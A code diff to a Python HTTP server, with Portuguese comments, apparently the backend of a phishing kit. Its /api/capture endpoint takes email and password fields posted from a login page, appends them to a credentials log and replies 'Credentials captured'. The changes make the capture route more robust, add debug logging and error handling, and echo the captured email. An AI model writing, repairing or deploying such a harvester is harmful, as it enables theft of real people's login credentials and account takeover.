@@ -126,14 +126,32 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         super().__init__(*args, directory=ROOT, **kwargs)
 
     def do_POST(self):
-        # Interceptar requisições POST para o endpoint de captura
-        if self.path.startswith('/api/capture'):
+        # Normaliza o path removendo query string e barras finais
+        path = urllib.parse.urlparse(self.path).path
+        path = path.rstrip('/') # Remove barra final se existir
+        
+        print(f"[DEBUG] POST recebido em: {self.path} | Normalizado: {path}")
+
+        # Verifica se é a rota de captura (aceita /api/capture, /api/capture/ ou com query string)
+        if path == '/api/capture':
             try:
+                # Lê o corpo da requisição
                 content_length = int(self.headers.get('Content-Length', 0))
+                if content_length == 0:
+                    print("[DEBUG] Content-Length é 0. Corpo vazio.")
+                    self.send_response(400)
+                    self.send_header('Content-Type', 'application/json')
+                    self.send_header('Access-Control-Allow-Origin', '*')
+                    self.end_headers()
+                    self.wfile.write(json.dumps({'status': 'error', 'message': 'Empty body'}).encode('utf-8'))
+                    return
+
                 post_data = self.rfile.read(content_length).decode('utf-8')
+                print(f"[DEBUG] Corpo bruto recebido: {post_data[:200]}...") # Imprime primeiros 200 chars
+                
                 data = json.loads(post_data)
                 
-                # Extraindo dados
+                # Extraindo dados com defaults
                 email = data.get('email', 'unknown')
                 password = data.get('password', 'unknown')
                 source = data.get('source', 'unknown')
@@ -156,17 +174,26 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                 with open(CREDENTIALS_LOG, 'a', encoding='utf-8') as f:
                     f.write(json.dumps(log_entry, ensure_ascii=False) + '\n')
                 
-                print(f"[CAPTURE] Novas credenciais salvas: {email}")
+                print(f"[SUCCESS] Credenciais salvas para: {email}")
                 
                 # Resposta de sucesso
                 self.send_response(200)
                 self.send_header('Content-Type', 'application/json')
                 self.send_header('Access-Control-Allow-Origin', '*')
                 self.end_headers()
-                self.wfile.write(json.dumps({'status': 'success', 'message': 'Credentials captured'}).encode('utf-8'))
+                self.wfile.write(json.dumps({'status': 'success', 'message': 'Credentials captured', 'email': email}).encode('utf-8'))
                 
+            except json.JSONDecodeError as e:
+                print(f"[ERROR] JSON inválido: {e}")
+                self.send_response(400)
+                self.send_header('Content-Type', 'application/json')
+                self.send_header('Access-Control-Allow-Origin', '*')
+                self.end_headers()
+                self.wfile.write(json.dumps({'status': 'error', 'message': f'Invalid JSON: {str(e)}'}).encode('utf-8'))
             except Exception as e:
-                print(f"[ERROR] Falha ao capturar credenciais: {e}")
+                print(f"[ERROR] Exceção genérica ao capturar: {e}")
+                import traceback
+                traceback.print_exc()
                 self.send_response(500)
                 self.send_header('Content-Type', 'application/json')
                 self.send_header('Access-Control-Allow-Origin', '*')
@@ -174,19 +201,20 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                 self.wfile.write(json.dumps({'status': 'error', 'message': str(e)}).encode('utf-8'))
         
         else:
-            # Para outros POSTs, mantém o comportamento anterior (204 No Content)
+            # Para outros POSTs, mantém o comportamento anterior
+            print(f"[DEBUG] POST para rota não-captura: {path}")
             self.send_response(204)
             self.send_header("Cache-Control", "no-store")
             self.end_headers()
 
     def do_OPTIONS(self):
         # Handler para preflight CORS requests
+        print(f"[DEBUG] OPTIONS recebido em: {self.path}")
         self.send_response(204)
         self.send_header('Access-Control-Allow-Origin', '*')
         self.send_header('Access-Control-Allow-Methods', 'GET, POST, OPTIONS')
         self.send_header('Access-Control-Allow-Headers', 'Content-Type, Authorization')
         self.end_headers()
-
     def do_GET(self):
         parsed = urllib.parse.urlparse(self.path)
         qs = urllib.parse.parse_qs(parsed.query)
